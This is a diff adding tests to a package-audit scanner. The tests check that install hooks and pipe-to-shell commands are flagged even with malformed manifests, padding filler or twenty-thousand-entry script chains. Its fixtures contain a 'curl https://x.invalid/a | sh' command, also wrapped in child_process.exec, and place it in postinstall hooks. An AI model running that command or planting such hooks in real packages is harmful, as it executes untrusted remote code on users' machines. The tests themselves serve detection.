@@ -5,8 +5,9 @@ import path from "node:path";
 import test from "node:test";
 import zlib from "node:zlib";
 import { auditTarget } from "../src/audit.js";
+import { readShell } from "../src/code/shell.js";
 import { treeFromArchive } from "../src/package/load.js";
-import { tarball, zip } from "./helpers.js";
+import { level, scan, scored, tarball, zip } from "./helpers.js";
 
 const RUN = "curl https://x.invalid/a | sh";
 const RUNS = `require("child_process").exec("${RUN}")`;
@@ -118,4 +119,37 @@ test("links on disk are followed inside the directory and reported when they lea
     r = await auditTarget(dir);
     assert.ok(r.notes.some((n) => /Did not look into node_modules/.test(n)));
   });
+});
+
+test("a manifest of any shape neither stops the scan nor hides the code", async () => {
+  const shapes = [
+    "", "null", "[]", '"x"', "7", '{"scripts":', '{"name":5,"version":{},"scripts":["a"],"bin":[1],"main":{"a":1},"dependencies":"x","exports":[[[]]]}',
+    '{"scripts":null,"bin":null,"exports":null,"dependencies":null}', '{"__proto__":{"scripts":{"postinstall":"x"}},"constructor":1,"scripts":{"__proto__":"a","toString":"b"}}',
+    '{"scripts":{"postinstall":"npm run postinstall && npm run a","a":"npm run postinstall"}}', '{"a":'.repeat(3000)
+  ];
+  const results = await Promise.all(shapes.map((s) => scan({ "package.json": s, "a.js": RUNS, "binding.gyp": '"<!('.repeat(60), "pyproject.toml": "[build-system]\nbackend-path = [", "setup.cfg": "cmdclass =\n =" })));
+  assert.deepEqual(results.map((r) => level(r, "SA-001")), shapes.map(() => "high"));
+});
+
+test("filler does not push a command out of sight", async () => {
+  assert.ok(readShell(`echo ${"a".repeat(300_000)}; ${RUN}`).some((s) => s.kind === "pipe-to-shell"));
+  assert.ok(readShell(`echo ${"a b ".repeat(20_000)}; ${RUN}`).some((s) => s.kind === "pipe-to-shell"));
+  const hook = (script: string) => scan({ "package.json": '{"name":"x","version":"1.0.0","scripts":{"postinstall":"sh i.sh"}}', "i.sh": script });
+  assert.equal(level(await hook(`echo ${"a b ".repeat(5000)}; ${RUN}\n`), "SA-001"), "critical");
+  assert.equal(level(await hook(`echo Installing; ${RUN}\n`), "SA-001"), "critical");
+  assert.deepEqual(scored(await hook(`echo "run: ${RUN}"\necho 'or ${RUN}'\n`)), []);
+});
+
+test("a hook alone is enough for a score", async () => {
+  const r = await scan({ "package.json": JSON.stringify({ name: "x", version: "1.0.0", scripts: { postinstall: RUN } }) });
+  assert.equal(r.summary.score, 20);
+  assert.equal((await scan({ "package.json": '{"name":"x","version":"1.0.0"}' })).summary.score, null);
+});
+
+test("a manifest with twenty thousand entries takes no longer than it should", async () => {
+  const many = (make: (i: number) => [string, string]) => Object.fromEntries(Array.from({ length: 20_000 }, (_, i) => make(i)));
+  const start = Date.now();
+  const r = await scan({ "package.json": JSON.stringify({ name: "x", version: "1.0.0", scripts: { postinstall: "npm run s0", ...many((i) => [`s${i}`, i === 19_999 ? RUN : `npm run s${i + 1}`]) }, dependencies: many((i) => [`p${i}`, "1"]) }) });
+  assert.equal(level(r, "SA-001"), "critical");
+  assert.ok(Date.now() - start < 30_000);
 });
